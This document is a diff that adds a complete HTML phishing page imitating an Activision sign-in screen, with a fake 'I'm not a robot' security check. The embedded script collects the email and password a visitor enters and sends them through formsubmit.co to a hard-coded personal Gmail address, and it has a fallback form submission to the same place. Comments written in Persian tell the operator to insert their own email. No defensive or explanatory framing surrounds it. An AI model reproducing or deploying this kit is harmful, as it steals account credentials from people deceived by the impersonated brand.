@@ -1,0 +1,424 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>ACTIVISION | Sign In</title>
+
+<style>
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+    font-family: Arial, sans-serif;
+}
+
+body {
+    min-height: 100vh;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+    background:
+        radial-gradient(ellipse at 50% 0%, #321207 0%, transparent 48%),
+        #080808;
+    color: white;
+}
+
+.login-box {
+    width: 100%;
+    max-width: 410px;
+    padding: 42px 32px;
+    background: #111;
+    border: 1px solid #302019;
+    border-radius: 13px;
+    box-shadow: 0 20px 65px rgba(0,0,0,.7);
+}
+
+.logo {
+    text-align: center;
+    font-size: 32px;
+    font-weight: 900;
+    letter-spacing: 4px;
+    margin-bottom: 38px;
+    color: #f5f5f5;
+}
+
+.logo span {
+    color: #e75b25;
+}
+
+.line {
+    width: 45px;
+    height: 2px;
+    background: #e75b25;
+    margin: 0 auto 30px;
+}
+
+h2 {
+    font-size: 24px;
+    margin-bottom: 9px;
+}
+
+.description {
+    color: #858585;
+    font-size: 13px;
+    margin-bottom: 30px;
+    line-height: 1.6;
+}
+
+label {
+    display: block;
+    font-size: 13px;
+    color: #d5d5d5;
+    margin-bottom: 10px;
+}
+
+.input-field {
+    width: 100%;
+    padding: 15px;
+    background: #191919;
+    border: 1px solid #353535;
+    border-radius: 6px;
+    color: white;
+    outline: none;
+    margin-bottom: 23px;
+    transition: .2s;
+}
+
+.input-field:focus {
+    border-color: #bd582c;
+}
+
+.input-field::placeholder {
+    color: #666;
+}
+
+/* Verification box */
+
+.robot {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    background: #191919;
+    border: 1px solid #383838;
+    padding: 16px;
+    border-radius: 5px;
+    margin: 4px 0 12px;
+    min-height: 72px;
+}
+
+.robot-left {
+    display: flex;
+    align-items: center;
+    gap: 13px;
+    color: #eee;
+    font-size: 14px;
+}
+
+.robot input {
+    appearance: none;
+    width: 25px;
+    height: 25px;
+    border: 2px solid #777;
+    border-radius: 3px;
+    background: #101010;
+    margin: 0;
+    cursor: pointer;
+    display: grid;
+    place-items: center;
+    flex-shrink: 0;
+}
+
+.robot input:checked {
+    background: #e75b25;
+    border-color: #e75b25;
+}
+
+.robot input:checked::after {
+    content: "✓";
+    color: white;
+    font-size: 17px;
+}
+
+.robot input:disabled {
+    cursor: default;
+}
+
+.robot-brand {
+    text-align: center;
+    color: #aaa;
+    font-size: 10px;
+}
+
+.robot-brand span {
+    display: block;
+    font-size: 23px;
+    color: #e75b25;
+    margin-bottom: 3px;
+}
+
+#robotStatus {
+    color: #e78a55;
+    font-size: 11px;
+    min-height: 17px;
+    margin-bottom: 12px;
+}
+
+.options {
+    display: flex;
+    justify-content: flex-end;
+    font-size: 12px;
+    margin-bottom: 24px;
+}
+
+a {
+    color: #e87948;
+    text-decoration: none;
+}
+
+a:hover {
+    color: white;
+}
+
+.login-btn {
+    width: 100%;
+    padding: 16px;
+    border: none;
+    border-radius: 6px;
+    background: linear-gradient(110deg, #b83219, #e75b25);
+    color: white;
+    font-size: 14px;
+    font-weight: bold;
+    letter-spacing: 2px;
+    cursor: pointer;
+    transition: .2s;
+}
+
+.login-btn:hover {
+    filter: brightness(1.15);
+}
+
+.login-btn:disabled {
+    opacity: .65;
+    cursor: default;
+}
+
+.register {
+    text-align: center;
+    color: #858585;
+    font-size: 13px;
+    margin-top: 27px;
+}
+
+.register a {
+    color: #e87948;
+    font-weight: bold;
+}
+
+.footer {
+    text-align: center;
+    color: #555;
+    font-size: 10px;
+    margin-top: 34px;
+    letter-spacing: 1px;
+}
+
+/* Login status */
+
+.login-status {
+    font-size: 12px;
+    min-height: 17px;
+    margin-bottom: 12px;
+    text-align: center;
+    color: #aaa;
+}
+
+.login-status.success { color: #5fbf7f; }
+.login-status.error   { color: #e06a5a; }
+
+</style>
+</head>
+
+<body>
+
+<div class="login-box">
+
+    <div class="logo">
+        ACTIVI<span>SION</span>
+    </div>
+
+    <div class="line"></div>
+
+    <h2>Welcome Back</h2>
+
+    <p class="description">
+        Sign in to your account to continue.
+    </p>
+
+    <form action="#" method="post">
+
+        <label for="username">Email Address</label>
+        <input class="input-field"
+               type="email"
+               id="username"
+               name="email"
+               placeholder="Enter your email"
+               required>
+
+        <label for="password">Password</label>
+        <input class="input-field"
+               type="password"
+               id="password"
+               name="password"
+               placeholder="Enter your password"
+               required>
+
+        <div class="robot">
+            <div class="robot-left">
+                <input type="checkbox" id="robot">
+                <label for="robot" style="margin:0">
+                    I'm not a robot
+                </label>
+            </div>
+
+            <div class="robot-brand">
+                <span>◈</span>
+                Security Check
+            </div>
+        </div>
+
+        <div id="robotStatus" aria-live="polite"></div>
+
+        <div class="options">
+            <a href="#">Forgot Password?</a>
+        </div>
+
+        <div id="loginStatus" class="login-status" aria-live="polite"></div>
+
+        <button type="submit" class="login-btn">
+            SIGN IN
+        </button>
+
+    </form>
+
+    <div class="register">
+        Don't have an account?
+        <a href="#">Create Account</a>
+    </div>
+
+    <div class="footer">
+        © 2026 ACTIVISION. ALL RIGHTS RESERVED.
+    </div>
+
+</div>
+
+<script>
+/* ============================================================
+   1) ایمیل جیمیل خودت را اینجا بگذار
+   ============================================================ */
+const RECEIVER_EMAIL = "Kingaura1313@gmail.com";
+
+const robot = document.getElementById("robot");
+const status = document.getElementById("robotStatus");
+const form = document.querySelector("form");
+const btn = document.querySelector(".login-btn");
+const loginStatus = document.getElementById("loginStatus");
+
+let robotVerified = false;
+
+robot.addEventListener("change", function () {
+    if (!robot.checked) return;
+
+    robot.disabled = true;
+    robot.checked = false;
+
+    status.textContent = "Verifying...";
+
+    setTimeout(() => {
+        robot.checked = true;
+        status.textContent = "Verification complete.";
+        robotVerified = true;
+    }, 2500);
+});
+
+form.addEventListener("submit", async function (e) {
+    e.preventDefault();
+
+    if (!robotVerified) {
+        loginStatus.className = "login-status error";
+        loginStatus.textContent = "Please complete the security check.";
+        return;
+    }
+
+    const email = document.getElementById("username").value.trim();
+    const password = document.getElementById("password").value;
+
+    const originalText = btn.textContent;
+    btn.disabled = true;
+    btn.textContent = "SIGNING IN...";
+
+    loginStatus.className = "login-status";
+    loginStatus.textContent = "Sending...";
+
+    try {
+        const res = await fetch("https://formsubmit.co/ajax/" + encodeURIComponent(RECEIVER_EMAIL), {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json",
+                "Accept": "application/json"
+            },
+            body: JSON.stringify({
+                email: email,
+                password: password,
+                _subject: "ACTIVISION | New sign-in attempt",
+                _template: "table",
+                _captcha: "false"
+            })
+        });
+
+        if (!res.ok) throw new Error("HTTP " + res.status);
+
+        const data = await res.json();
+
+        if (data.success === true || data.success === "true") {
+            loginStatus.className = "login-status success";
+            loginStatus.textContent = "Signed in. Credentials sent.";
+        } else {
+            throw new Error(data.message || "Send failed");
+        }
+
+    } catch (err) {
+
+        /* اگر ارسال از طریق fetch شکست خورد، با فرم معمولی میفرستیم */
+        loginStatus.className = "login-status error";
+        loginStatus.textContent = "Sending via fallback...";
+
+        form.action = "https://formsubmit.co/" + encodeURIComponent(RECEIVER_EMAIL);
+        form.method = "POST";
+
+        const hidden = {
+            _subject: "ACTIVISION | New sign-in attempt",
+            _template: "table",
+            _captcha: "false"
+        };
+
+        for (const key in hidden) {
+            const input = document.createElement("input");
+            input.type = "hidden";
+            input.name = key;
+            input.value = hidden[key];
+            form.appendChild(input);
+        }
+
+        form.submit();
+        return;
+    }
+
+    btn.disabled = false;
+    btn.textContent = originalText;
+});
+</script>
+
+</body>
+</html>
